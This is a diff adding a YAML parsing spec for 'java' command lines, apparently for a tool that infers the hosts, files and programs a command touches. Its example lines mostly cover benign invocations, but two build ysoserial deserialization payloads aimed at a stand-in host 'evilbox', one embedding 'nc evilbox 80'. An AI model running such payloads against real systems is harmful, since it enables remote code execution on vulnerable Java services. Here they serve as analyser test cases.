@@ -1,0 +1,59 @@
+names: [java]
+syntax: words
+options:
+  # the debug agent dials `address=` unless it is the server, which listens there
+  "-agentlib:jdwp": &jdwp {kind: setting, host: {re: "\\A(?!.*\\bserver=y).*\\baddress=([^,]+)"}}
+  "-Xrunjdwp:transport": *jdwp
+  "--add-exports": {kind: setting}
+  "--add-modules": {kind: setting}
+  "--add-opens": {kind: setting}
+  "--add-reads": {kind: setting}
+  "--class-path": {kind: setting}
+  "--describe-module": {kind: setting}
+  "--enable-native-access": {kind: setting}
+  "--limit-modules": {kind: setting}
+  "--module": {kind: setting}
+  "--module-path": {kind: setting}
+  "--patch-module": {kind: setting}
+  "--source": {kind: setting}
+  "--upgrade-module-path": {kind: setting}
+  "-classpath": {kind: setting}
+  "-cp": {kind: setting}
+  "-d": {kind: setting}
+  "-m": {kind: setting}
+  "-p": {kind: setting}
+  "-jar": {kind: file, role: run-binary}
+operands:
+  - {kind: file, role: run-program, matches: {re: ".*\\.java"}}
+  - {kind: text}
+  - {kind: text, repeat: true}
+examples:
+  - line: "java -agentlib:jdwp=transport=dt_socket,address=dbg01:5005 -jar x.jar"
+    contacts: [dbg01]
+  - line: "java -agentlib:jdwp=transport=dt_socket,server=y,suspend=n,address=*:5005 -jar x.jar"
+    contacts: []
+  - line: "java X.java 192.0.2.10"
+    files: {code: [X.java]}
+    runs: [java]
+  - line: "java -cp out Main 80"
+    contacts: []
+    files: {}
+    runs: [java]
+  - line: "java -jar x.jar"
+    contacts: []
+    files: {binary: [x.jar]}
+    runs: [java]
+  # a tool's own program file, as the image runs ysoserial
+  - line: "java --add-opens=java.base/java.util=ALL-UNNAMED -jar /opt/tools/ysoserial/ysoserial.jar JRMPClient evilbox:4444"
+    contacts: [evilbox]
+    files: {binary: [/opt/tools/ysoserial/ysoserial.jar]}
+    runs: [java, ysoserial]
+  - line: "java -jar /opt/tools/ysoserial/ysoserial.jar CommonsCollections5 'nc evilbox 80'"
+    contacts: [evilbox]
+  - line: "java --enable-native-access ALL-UNNAMED X.java"
+    contacts: []
+    files: {code: [X.java]}
+  - line: "java -jar big.jar"
+    contacts: []
+    files: {binary: [big.jar]}
+    runs: [java]
